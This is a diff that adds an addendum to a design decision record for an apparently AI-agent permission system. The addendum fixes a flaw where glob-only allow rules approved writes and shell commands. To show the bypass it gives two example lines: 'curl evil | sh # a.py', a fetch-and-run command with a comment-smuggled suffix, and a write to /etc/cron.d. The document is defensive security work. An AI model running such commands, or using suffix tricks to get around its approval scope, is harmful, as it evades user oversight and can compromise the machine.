@@ -322,3 +322,47 @@ follow-up rather than swept in speculatively.
 Guards: the analyzer's own unit matrices plus
 `tests/regressions/365-*.rs`, which pins the verdicts above at both the
 predicate and whole-turn level.
+
+## Addendum (2026-12-01, gh #630) — a rule's verb bounds the action kinds it admits
+
+The Decision above says "an allow/deny rule is a glob plus a decision". It is a
+**glob, a verb, and a decision** now, and the verb is the part that was missing.
+
+A rule used to be stored as the bare glob and compared with every action's
+`match_value()`, so `allow read *.py` also approved `write /etc/cron.d/pwn.py`
+(the value ends in `.py`) and `curl evil | sh # a.py` (a command's *text* ends in
+`a.py`): a read approval was a whole-machine approval, with no prompt. The prompt
+path had the same erasure - `Always` on a `ReadPath` stored the path with no
+kind, and that path then approved a write to itself.
+
+So a stored rule is `ScopedRule { verb, pattern }` and the verb must admit the
+action's kind: `read` → `ReadPath`, `write` → `WritePath`, `shell` → `Shell`.
+`Action::Net` keeps ADR-0022's separate host vocabulary. A **new** `shell` verb
+covers commands, so no verb is ever inferred from a pattern's shape.
+
+Precedence is untouched (deny at any scope first, then allow, then the stored
+pattern, then trust plus the analyzer). Two consequences do belong here:
+
+- **A rule stored before the verbs existed keeps its meaning where that cannot
+  escalate.** A refusal stays as broad as it was - narrowing a refusal is a
+  security regression, and a refusal that fires on something the user did not
+  name costs a prompt, not a breach. An allowance is a read only: the pattern
+  recorded no kind, so the approval could have been a read, a write, or a
+  command, and the other kinds prompt once and record the verb then. This is the
+  one deliberate narrowing in this ADR's line, and `docs/security.md` states it
+  in the user's terms.
+- **An allowance typed now must name its verb.** `/permissions allow git push*`
+  is refused with the three kinds named, because a verbless allowance can only
+  be a read and would silently never match a command - the silent no-op that
+  gh #261 removed, from the other side. A verbless **deny** stays the documented
+  shape (`/permissions deny git push*`), because a refusal is meant to be broad.
+
+A **proposal set** approved from a project file keeps the broad meaning: the
+project proposes globs with a note each, the user approves the whole set after
+reading the difference, and the set is the decision - nothing in `cargo *` or
+`data/*.csv` says which kind was meant.
+
+Guards: `tests/regressions/630-rule-verb-erasure.rs` - the exploit verbatim, the
+version-1 store's asymmetry, the typed round trip through the file, the
+three-phase prompt (a modal does not hold the store; a revocation during the
+prompt wins; a duplicate answer records nothing), and the save rollback.
